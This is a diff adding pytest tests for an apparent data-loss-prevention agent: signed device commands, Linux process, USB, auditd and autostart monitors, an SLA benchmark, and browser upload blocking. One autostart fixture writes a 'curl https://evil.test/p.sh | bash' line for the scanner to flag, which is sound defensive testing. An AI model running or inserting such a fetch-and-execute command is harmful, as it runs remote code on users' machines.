+        # 3. refresh_policy pulls backend policy + caches locally
+        pol_cmd = client.post(
+            "/api/v1/commands",
+            headers=hdr,
+            json={"device_id": "PC-CMD-01", "command_type": "refresh_policy"},
+        )
+        assert pol_cmd.status_code == 200
+        agent._handle_signed_command(pol_cmd.json())
+        assert completed_reports[-1]["result"]["refreshed"] is True
+        assert (tmp_path / ".policy_cache.json").exists()
+
+        # 4. block_usb enables & lifts removable USB write guard
+        usb_on = client.post(
+            "/api/v1/commands",
+            headers=hdr,
+            json={"device_id": "PC-CMD-01", "command_type": "block_usb", "block": True, "reason": "Strict USB lock"},
+        )
+        agent._handle_signed_command(usb_on.json())
+        assert agent.usb_monitor.usb_blocked is True
+
+        # 5. isolate_device preserves management WSS host cleanly without dangerous shell mutating host network
+        iso_cmd = client.post(
+            "/api/v1/commands",
+            headers=hdr,
+            json={"device_id": "PC-CMD-01", "command_type": "isolate_device", "isolate": True},
+        )
+        agent._handle_signed_command(iso_cmd.json())
+        assert completed_reports[-1]["result"]["isolated"] is True
+        assert "127.0.0.1:8000" in completed_reports[-1]["result"]["management_channel_preserved"]
+        agent.client.close()
+
+
+def test_linux_endpoint_adapter_proc_usb_auditd_and_startup(tmp_path: Path) -> None:
+    """Verify Linux cross-platform /proc, /sys/block, /proc/mounts, auditd, dpkg, and autostart monitors."""
+    import sys as _sys
+
+    agent_dir = Path(__file__).resolve().parents[1] / "agent"
+    if str(agent_dir) not in _sys.path:
+        _sys.path.insert(0, str(agent_dir))
+
+    from dlp_agent.linux_monitor import (
+        list_linux_installed_apps,
+        list_linux_process_names,
+        list_linux_removable_mounts,
+        parse_auditd_line,
+        read_linux_auditd_events,
+        scan_linux_startup_items,
+    )
+
+    # 1. /proc process discovery
+    proc_dir = tmp_path / "proc"
+    (proc_dir / "1201").mkdir(parents=True)
+    (proc_dir / "1201" / "comm").write_text("rclone\n", encoding="utf-8")
+    (proc_dir / "1202").mkdir(parents=True)
+    (proc_dir / "1202" / "cmdline").write_bytes(b"/usr/bin/python3\x00-m\x00app\x00")
+    procs = list_linux_process_names(proc_dir)
+    assert "rclone" in procs and "python3" in procs
+
+    # 2. Removable USB block & mount discovery
+    sys_blk = tmp_path / "sys_block"
+    (sys_blk / "sdb").mkdir(parents=True)
+    (sys_blk / "sdb" / "removable").write_text("1\n", encoding="utf-8")
+    (sys_blk / "sda").mkdir(parents=True)
+    (sys_blk / "sda" / "removable").write_text("0\n", encoding="utf-8")
+    usb_mnt = tmp_path / "media" / "usb_drive"
+    usb_mnt.mkdir(parents=True)
+    mounts_file = tmp_path / "mounts"
+    mounts_file.write_text(f"/dev/sda1 / ext4 rw 0 0\n/dev/sdb1 {usb_mnt} vfat rw 0 0\n", encoding="utf-8")
+    usb_mounts = list_linux_removable_mounts(sys_blk, mounts_file)
+    assert "sdb1" in usb_mounts and usb_mounts["sdb1"] == usb_mnt and "sda1" not in usb_mounts
+
+    # 3. Auditd parsing + file tailing
+    audit_log = tmp_path / "audit.log"
+    audit_log.write_text(
+        'type=SYSCALL msg=audit(170000:1): arch=c000003e pid=888 uid=1000 comm="bash" exe="/bin/bash" name="/tmp/exfil.sh"\n',
+        encoding="utf-8",
+    )
+    events = read_linux_auditd_events(audit_log)
+    assert len(events) == 1 and events[0]["suspicious"] is True and parse_auditd_line("invalid") is None
+
+    # 4. Linux XDG autostart & dpkg installed packages
+    auto_dir = tmp_path / "autostart"
+    auto_dir.mkdir(parents=True)
+    (auto_dir / "bad.desktop").write_text("[Desktop Entry]\nExec=curl https://evil.test/p.sh | bash\n", encoding="utf-8")
+    checked, flagged = scan_linux_startup_items(user_autostart_dir=auto_dir, system_autostart_dir=tmp_path / "none1", systemd_user_dir=tmp_path / "none2")
+    assert checked == 1 and len(flagged) == 1
+
+    dpkg = tmp_path / "status"
+    dpkg.write_text("Package: rclone\nStatus: install ok installed\nMaintainer: Ubuntu Dev\nVersion: 1.66\n\n", encoding="utf-8")
+    pkgs = list_linux_installed_apps(dpkg)
+    assert len(pkgs) == 1 and pkgs[0]["name"] == "rclone"
+
+
+def test_sla_benchmark_suite_passes_under_5s_cloud_sla() -> None:
+    """Run Section 11 benchmark suite and verify < 5000 ms cloud SLA and zero dropped offline events."""
+    import sys as _sys
+
+    scripts_dir = Path(__file__).resolve().parents[1] / "scripts"
+    if str(scripts_dir) not in _sys.path:
+        _sys.path.insert(0, str(scripts_dir))
+    from benchmark_sla import run_sla_benchmarks
+
+    res = run_sla_benchmarks(output_md=None)
+    assert res["sla_5s_passed"] is True
+    assert res["e2e_event_p95_ms"] < 5000.0
+    assert res["offline_flush_count"] == 25
+    assert res["offline_flush_dropped"] == 0
+    assert res["synthetic_accuracy"]["precision"] >= 0.85
+    assert res["synthetic_accuracy"]["recall"] >= 0.85
+
+
+def test_browser_upload_guard_auto_connects_all_devices_and_attributes_alerts(
+    tmp_path: Path, monkeypatch
+) -> None:
+    """Verify connecting Desktop or Mobile automatically activates Browser Upload Guard & attributes blocked upload alerts."""
+    _setup_env(tmp_path, monkeypatch)
+    app = create_app()
+    with TestClient(app) as client:
+        assert client.post("/api/v1/auth/register", json={"username": "brw_admin", "password": "StrongPassword123!"}).status_code == 201
+        tok = client.post("/api/v1/auth/login", json={"username": "brw_admin", "password": "StrongPassword123!"}).json()["access_token"]
+        hdr = {"Authorization": f"Bearer {tok}"}
+
+        # 1. Connect Desktop + Phone -> both auto-register in Browser Upload DLP Guard status
+        assert client.post(
+            "/api/v1/devices/enroll",
+            headers=hdr,
+            json={
+                "device_id": "DESKTOP-WIN-01",
+                "device_name": "DESKTOP-WIN-01",
+                "owner_username": "brw_admin",
+                "os_platform": "Windows 11",
+                "device_category": "Laptop/PC",
+            },
+        ).status_code == 200
+        assert client.post(
+            "/api/v1/devices/enroll",
+            headers=hdr,
+            json={
+                "device_id": "PHONE-VIVO-V17",
+                "device_name": "Vivo V17",
+                "owner_username": "brw_admin",
+                "os_platform": "Android 12 (Phone)",
+                "device_model": "vivo 1919",
+                "device_category": "Phone",
+                "browser_agent": "Chrome 132",
+            },
+        ).status_code == 200
+
+        st = client.get("/api/v1/browser/status", headers=hdr)
+        assert st.status_code == 200
+        sdata = st.json()
+        assert sdata["status"] == "online"
+        assert sdata["online_count"] >= 2
+        by_id = {ext["extension_id"]: ext for ext in sdata["extensions"]}
+        assert by_id["DESKTOP-WIN-01"]["is_mobile"] is False
+        assert by_id["PHONE-VIVO-V17"]["is_mobile"] is True
+        assert by_id["PHONE-VIVO-V17"]["device_name"] == "Vivo V17"
+
+        # 2. Trigger browser upload block on PHONE-VIVO-V17 -> creates alert attributed to PHONE-VIVO-V17 & updates counters
+        chk = client.post(
+            "/api/v1/browser/upload-check",
+            headers=hdr,
+            json={
+                "device_id": "PHONE-VIVO-V17",
+                "destination_url": "https://mega.nz/upload",
+                "file_name": "Customer_Aadhaar.txt",
+                "content_text": "CONFIDENTIAL Customer Aadhaar 799273987131 PAN ABCDE1234F",
+            },
+        )
+        assert chk.status_code == 200
+        cdata = chk.json()
+        assert cdata["allowed"] is False and cdata["action"] == "BLOCK"
+        assert cdata["alert_id"] is not None
+
+        alerts = client.get("/api/v1/alerts", headers=hdr).json()
+        assert any(a["device_id"] == "PHONE-VIVO-V17" and a["id"] == cdata["alert_id"] for a in alerts)
+
+        st2 = client.get("/api/v1/browser/status", headers=hdr).json()
+        by_id2 = {ext["extension_id"]: ext for ext in st2["extensions"]}
+        assert by_id2["PHONE-VIVO-V17"]["scanned_uploads"] == 1
+        assert by_id2["PHONE-VIVO-V17"]["blocked_uploads"] == 1
+        assert by_id2["PHONE-VIVO-V17"]["last_page_host"] == "mega.nz"
+
+        # 3. Removing PHONE-VIVO-V17 also removes its browser upload guard registration cleanly
+        assert client.delete("/api/v1/devices/PHONE-VIVO-V17", headers=hdr).status_code == 200
+        st3 = client.get("/api/v1/browser/status", headers=hdr).json()
+        assert all(ext["extension_id"] != "PHONE-VIVO-V17" for ext in st3["extensions"])
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
